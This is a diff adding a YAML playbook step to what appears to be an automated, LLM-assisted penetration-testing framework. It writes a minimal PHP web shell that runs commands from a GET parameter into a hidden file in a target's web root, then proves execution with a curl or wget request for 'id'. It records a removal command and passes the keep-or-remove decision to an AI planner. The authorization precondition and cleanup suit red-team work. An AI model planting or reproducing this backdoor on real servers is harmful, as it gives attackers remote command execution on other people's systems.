@@ -1,0 +1,107 @@
+id: persist-webshell
+match:
+  goal_type: [post]
+  asset_type: [web, host, service]
+  prior_state:
+    - target-authorization-confirmed
+notes: "Web-shell placement on authorized {host}: writes a minimal PHP command shell as {web_root}/.forge-{task_id}.php, prints one machine-readable inverse_json record that removes exactly that file, then proves execution through {webshell_url} with a single timeout-bounded request. persist-restore and ticket-31 cleanup replay the inverse. The guard skips cleanly when neither curl nor wget is present; the command output is masked and no file is downloaded."
+vars: [web_root, webshell_url]
+noise: 5
+entry: low-priv-creds
+produces:
+  - persistence
+reversible: true
+preconditions:
+  - target-authorization-confirmed
+  - file-write
+  - web-root-writable
+steps:
+  - tool: bash
+    transport: target
+    params:
+      command: |
+        for b in bash curl wget timeout; do
+          if command -v "$b" >/dev/null 2>&1; then
+            echo "tool_$b=present"
+          else
+            echo "tool_$b=absent"
+          fi
+        done
+        if ! command -v curl >/dev/null 2>&1 && ! command -v wget >/dev/null 2>&1; then
+          echo "skip=persist-webshell missing=curl,wget"
+          exit 0
+        fi
+      guard_tools: "bash curl wget timeout"
+      max_attempts: 1
+      delay_seconds: 1
+    needs_llm: false
+    timeout_seconds: 15
+    continue_on_error: false
+  - tool: bash
+    transport: target
+    params:
+      command: |
+        mask_secret() {
+          sed -E 's/([0-9A-Fa-f]{32,64})/***masked***/g; s/([Pp]assword[[:space:]]*[:=][[:space:]]*)[^[:space:]]+/\1***masked***/g'
+        }
+        path="{web_root}/.forge-{task_id}.php"
+        if [ ! -d "{web_root}" ] || [ ! -w "{web_root}" ]; then
+          echo "web_root=not_writable webshell=skipped"
+          exit 0
+        fi
+        printf '%s\n' 'inverse_json={"action":"write webshell .forge-{task_id}.php","inverse":"rm -f \"{web_root}/.forge-{task_id}.php\"","target":"{web_root}/.forge-{task_id}.php"}'
+        umask 022
+        printf '%s\n' '<?php if(isset($_GET["c"])){echo shell_exec($_GET["c"]);} ?>' > "$path" 2>/dev/null
+        if [ -s "$path" ]; then
+          echo "webshell=written path=$path"
+        else
+          echo "webshell=write_failed path=$path"
+        fi
+      max_attempts: 1
+      delay_seconds: 1
+    needs_llm: false
+    timeout_seconds: 20
+    continue_on_error: true
+  - tool: bash
+    transport: target
+    params:
+      command: |
+        mask_secret() {
+          sed -E 's/([0-9A-Fa-f]{32,64})/***masked***/g; s/([Pp]assword[[:space:]]*[:=][[:space:]]*)[^[:space:]]+/\1***masked***/g'
+        }
+        if command -v curl >/dev/null 2>&1; then
+          out=$(timeout 15 curl -fsS -m 10 "{webshell_url}?c=id" 2>&1)
+        else
+          out=$(timeout 15 wget -qO- "{webshell_url}?c=id" 2>&1)
+        fi
+        printf '%s\n' "$out" | mask_secret | head -n 3
+        if printf '%s' "$out" | grep -qE 'uid=[0-9]+'; then
+          echo "webshell_exec=confirmed"
+        else
+          echo "webshell_exec=unconfirmed"
+        fi
+      max_attempts: 1
+      delay_seconds: 1
+    needs_llm: false
+    timeout_seconds: 30
+    continue_on_error: true
+  - tool: bash
+    transport: target
+    params:
+      command: |
+        if [ -f "{web_root}/.forge-{task_id}.php" ]; then
+          echo "webshell_verify=present path={web_root}/.forge-{task_id}.php"
+        else
+          echo "webshell_verify=absent path={web_root}/.forge-{task_id}.php"
+        fi
+        echo "webshell_inverse=ready rm -f {web_root}/.forge-{task_id}.php"
+    needs_llm: false
+    timeout_seconds: 15
+    continue_on_error: false
+  - tool: bash
+    params:
+      handoff: planner
+      objective: 'Decide whether the .forge-{task_id}.php shell under {web_root} on {host} stays or is restored now. The recorded inverse removes exactly that file; never place a shell without a clean removal pair, and prefer restoring once the execution proof is recorded.'
+    needs_llm: true
+    timeout_seconds: 1
+    continue_on_error: false
